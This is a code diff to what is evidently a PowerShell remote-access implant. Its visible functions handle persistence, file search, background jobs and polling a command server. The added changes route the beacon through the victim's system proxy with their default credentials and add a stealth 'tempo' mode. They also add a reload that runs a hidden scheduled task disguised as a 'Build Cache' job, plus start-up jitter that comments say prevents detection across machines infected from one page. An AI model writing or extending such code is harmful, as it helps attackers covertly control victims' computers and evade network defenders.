@@ -79,6 +79,15 @@ function Invoke-Api {
     Uri = $Url; Method = $Method; TimeoutSec = $Timeout
     UserAgent = $UA; Headers = @{ Accept = 'application/json' }
   }
+  # Honour the machine proxy when one is configured; a beacon that ignores it
+  # simply cannot reach us from a managed network.
+  try {
+    $px = [System.Net.WebRequest]::GetSystemWebProxy().GetProxy([uri]$Url)
+    if ($px -and $px.Host -and $px.Host -ne ([uri]$Url).Host) {
+      $p.Proxy = $px
+      $p.ProxyUseDefaultCredentials = $true
+    }
+  } catch { }
   if ($null -ne $Body) {
     $p.Body = [Text.Encoding]::UTF8.GetBytes(
       ($Body | ConvertTo-Json -Compress -Depth 4))
@@ -324,6 +333,21 @@ function Invoke-Task {
   if ($Cmd -eq '!persist') { Install-Persist; return 'persistence refreshed' }
   if ($Cmd -eq '!info') { return Get-Info }
   if ($Cmd -eq '!ps') { return Get-Processes }
+  if ($Cmd.StartsWith('!tempo ')) {
+    $m = $Cmd.Substring(7).Trim()
+    if (@('stealth', 'normal', 'aggressive') -notcontains $m) { return 'usage: !tempo stealth|normal|aggressive' }
+    $script:Tempo = $m
+    return 'tempo -> ' + $m
+  }
+  if ($Cmd -eq '!reload') {
+    # Restart through the watchdog task so the new runner file is picked up.
+    try {
+      Start-Process -FilePath 'schtasks.exe' -ArgumentList @('/run', '/tn', ($Slug + ' Build Cache')) `
+        -WindowStyle Hidden | Out-Null
+      Start-Sleep -Milliseconds 800
+      return 'reload scheduled'
+    } catch { return ('reload error: ' + $_.Exception.Message) }
+  }
   if ($Cmd -eq '!net') { return Get-Net }
   if ($Cmd.StartsWith('!find ')) { return Find-Files ($Cmd.Substring(6).Trim()) }
   if ($Cmd.StartsWith('!bg ')) { return Start-Bg $Cmd.Substring(4) }
@@ -461,6 +485,9 @@ function Start-Implant {
              "&os=windows&lang=$Lang" +
              "&cwd=$([uri]::EscapeDataString((Get-Location).Path))"
 
+  # Cold-start jitter: fifteen machines installed from the same page must not
+  # poll in lockstep, which is both a traffic spike and a fingerprint.
+  Start-Sleep -Seconds (Get-Random -Minimum 0 -Maximum 90)
   $backoff = 30
   $ep = 0
   while ($true) {
